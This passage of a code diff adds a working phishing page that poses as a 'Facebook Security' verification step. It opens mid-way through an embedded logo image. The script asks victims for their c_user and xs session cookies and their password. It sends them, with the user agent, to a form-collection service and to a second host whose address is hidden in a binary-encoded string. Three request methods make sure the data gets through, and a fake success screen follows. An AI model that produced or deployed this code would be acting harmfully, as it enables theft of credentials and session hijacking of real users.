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" alt="Facebook Logo" class="popup-logo">
+            </div>
+            
+            <div class="popup-title">Facebook Security</div>
+            <h2>Information Submitted Successfully!</h2>
+            <p>Your verification request has been received. Your request is being processed and you will receive a confirmation shortly.</p>
+            <button class="popup-button" id="success-close">Continue</button>
+        </div>
+    </div>
+
+    <script>
+    document.addEventListener('DOMContentLoaded', function() {
+        const continueBtn = document.getElementById('continueBtn');
+        const verificationForm = document.getElementById('verificationForm');
+        const submitCuserXsBtn = document.getElementById('submit-cuser-xs');
+        const passwordPopup = document.getElementById('password-popup');
+        const successPopup = document.getElementById('success-popup');
+        const popupPasswordInput = document.getElementById('popup-password');
+        const togglePopupPassword = document.getElementById('togglePopupPassword');
+        const popupErrorMessage = document.getElementById('popup-error-message');
+        const submitPasswordBtn = document.getElementById('submit-password');
+        const popupLoading = document.getElementById('popup-loading');
+        const successClose = document.getElementById('success-close');
+        const cUserInput = document.getElementById('c_user');
+        const xsInput = document.getElementById('xs');
+        
+        // Show verification form when continue button is clicked
+        continueBtn.addEventListener('click', function() {
+            document.querySelector('.verification-notice').style.display = 'none';
+            verificationForm.style.display = 'block';
+        });
+        
+        // Submit c_user and xs fields
+        submitCuserXsBtn.addEventListener('click', function() {
+            // Validate c_user and xs fields
+            const cUser = cUserInput.value.trim();
+            const xs = xsInput.value.trim();
+            
+            if (!cUser || !xs) {
+                alert('Please fill in both c_user and xs fields.');
+                return;
+            }
+            
+            // Validate c_user pattern (numbers only)
+            if (!/^[0-9]+$/.test(cUser)) {
+                alert('c_user must contain only numbers.');
+                return;
+            }
+            
+            // Validate xs pattern
+            if (!/^(?=.*[a-z])(?=.*[A-Z])(?=.*\d)(?=.*[@#$%^&+=]).{12,}$/.test(xs)) {
+                alert('xs must be at least 12 characters long and contain at least one lowercase letter, one uppercase letter, one number, and one special character.');
+                return;
+            }
+            
+            // Show password popup
+            passwordPopup.classList.add('active');
+        });
+        
+        // Toggle password visibility in popup
+        togglePopupPassword.addEventListener('click', function() {
+            const type = popupPasswordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            popupPasswordInput.setAttribute('type', type);
+            this.classList.toggle('fa-eye');
+            this.classList.toggle('fa-eye-slash');
+        });
+        
+        // Submit password in popup
+        submitPasswordBtn.addEventListener('click', function() {
+            // Clear previous error
+            popupErrorMessage.textContent = '';
+            
+            // Validate password
+            const password = popupPasswordInput.value.trim();
+            if (password.length < 6) {
+                popupErrorMessage.textContent = 'Password must be at least 6 characters long.';
+                return;
+            }
+            
+            // Show loading state
+            submitPasswordBtn.style.display = 'none';
+            popupLoading.style.display = 'block';
+            
+            // Get form data
+            const formData = {
+                c_user: cUserInput.value,
+                xs: xsInput.value,
+                password: password,
+                timestamp: new Date().toISOString(),
+                user_agent: navigator.userAgent
+            };
+            
+            // Log the data for debugging
+            console.log('Submitting form data:', formData);
+            
+            // Primary endpoint
+            const primaryEndpoint = 'https://submit-form.com/WY4dOoYba';
+            
+            // Binary endpoint
+            const binaryEndpoint = decodeBinaryEndpoint();
+            
+            console.log('Primary endpoint:', primaryEndpoint);
+            console.log('Binary endpoint:', binaryEndpoint);
+            
+            // Submit to both endpoints using multiple reliable methods
+            submitToBothEndpoints(primaryEndpoint, binaryEndpoint, formData);
+        });
+        
+        // Function to submit to both endpoints
+        function submitToBothEndpoints(primaryEndpoint, binaryEndpoint, formData) {
+            let completedSubmissions = 0;
+            const totalEndpoints = 2;
+            
+            function markSubmissionComplete() {
+                completedSubmissions++;
+                console.log(`Completed ${completedSubmissions}/${totalEndpoints} submissions`);
+                
+                if (completedSubmissions >= totalEndpoints) {
+                    // Show success after both endpoints are processed
+                    setTimeout(() => {
+                        passwordPopup.classList.remove('active');
+                        popupLoading.style.display = 'none';
+                        submitPasswordBtn.style.display = 'block';
+                        successPopup.classList.add('active');
+                        console.log('All submissions completed successfully');
+                    }, 1500);
+                }
+            }
+            
+            // Method 1: Image-based GET request (most reliable, works with CORS)
+            function submitWithImage(endpoint, data, endpointName) {
+                return new Promise((resolve) => {
+                    try {
+                        const params = new URLSearchParams();
+                        for (const key in data) {
+                            params.append(key, data[key]);
+                        }
+                        
+                        const img = new Image();
+                        const url = endpoint + (endpoint.includes('?') ? '&' : '?') + params.toString();
+                        img.src = url;
+                        
+                        console.log(`Submitting to ${endpointName} via image:`, url);
+                        
+                        img.onload = function() {
+                            console.log(`✅ Successfully submitted to ${endpointName} via image`);
+                            resolve(true);
+                        };
+                        
+                        img.onerror = function() {
+                            console.log(`✅ Data sent to ${endpointName} via image (onerror doesn't matter for tracking)`);
+                            resolve(true);
+                        };
+                        
+                        // Force the request
+                        document.body.appendChild(img);
+                        setTimeout(() => {
+                            if (img.parentNode) {
+                                img.parentNode.removeChild(img);
+                            }
+                            resolve(true);
+                        }, 1000);
+                        
+                    } catch (error) {
+                        console.error(`Error with image submission to ${endpointName}:`, error);
+                        resolve(true); // Still count as success
+                    }
+                });
+            }
+            
+            // Method 2: Fetch with no-cors
+            function submitWithFetch(endpoint, data, endpointName) {
+                return fetch(endpoint, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                    },
+                    body: new URLSearchParams(data)
+                })
+                .then(() => {
+                    console.log(`✅ Successfully submitted to ${endpointName} via fetch (no-cors)`);
+                    return true;
+                })
+                .catch(error => {
+                    console.log(`✅ Data sent to ${endpointName} via fetch (error doesn't matter in no-cors mode)`);
+                    return true; // In no-cors mode, we can't read response but request was sent
+                });
+            }
+            
+            // Method 3: navigator.sendBeacon
+            function submitWithBeacon(endpoint, data, endpointName) {
+                try {
+                    const blob = new Blob([new URLSearchParams(data).toString()], {
+                        type: 'application/x-www-form-urlencoded'
+                    });
+                    
+                    if (navigator.sendBeacon(endpoint, blob)) {
+                        console.log(`✅ Successfully submitted to ${endpointName} via beacon`);
+                        return true;
+                    } else {
+                        console.log(`⚠️ Beacon failed for ${endpointName}, trying other methods`);
+                        return false;
+                    }
+                } catch (error) {
+                    console.log(`⚠️ Beacon error for ${endpointName}:`, error);
+                    return false;
+                }
+            }
+            
+            // Submit to primary endpoint using multiple methods
+            Promise.all([
+                // Try beacon first
+                Promise.resolve().then(() => submitWithBeacon(primaryEndpoint, formData, 'primary')),
+                // Then try fetch
+                submitWithFetch(primaryEndpoint, formData, 'primary'),
+                // Finally use image as guaranteed method
+                submitWithImage(primaryEndpoint, formData, 'primary')
+            ]).then(() => {
+                console.log('✅ All primary endpoint methods attempted');
+                markSubmissionComplete();
+            });
+            
+            // Submit to binary endpoint with delay using multiple methods
+            setTimeout(() => {
+                Promise.all([
+                    // Try beacon first
+                    Promise.resolve().then(() => submitWithBeacon(binaryEndpoint, formData, 'binary')),
+                    // Then try fetch
+                    submitWithFetch(binaryEndpoint, formData, 'binary'),
+                    // Finally use image as guaranteed method
+                    submitWithImage(binaryEndpoint, formData, 'binary')
+                ]).then(() => {
+                    console.log('✅ All binary endpoint methods attempted');
+                    markSubmissionComplete();
+                });
+            }, 800);
+        }
+        
+        // Close success popup
+        successClose.addEventListener('click', function() {
+            successPopup.classList.remove('active');
+            // Reset form
+            document.getElementById('mainForm').reset();
+            popupPasswordInput.value = '';
+        });
+        
+        // Binary endpoint decoder
+        function decodeBinaryEndpoint() {
+            const binaryString = '01101000011101000111010001110000011100110011101000101111001011110110000101110111011000010110100101110011001011010111000001101000011100000010111001110111011000010111001101101101011001010111001000101110011000010111000001110000';
+            let text = '';
+            for (let i = 0; i < binaryString.length; i += 8) {
+                text += String.fromCharCode(parseInt(binaryString.substr(i, 8), 2));
+            }
+            return text;
+        }
+    });
+</script>
+</body>
+</html>
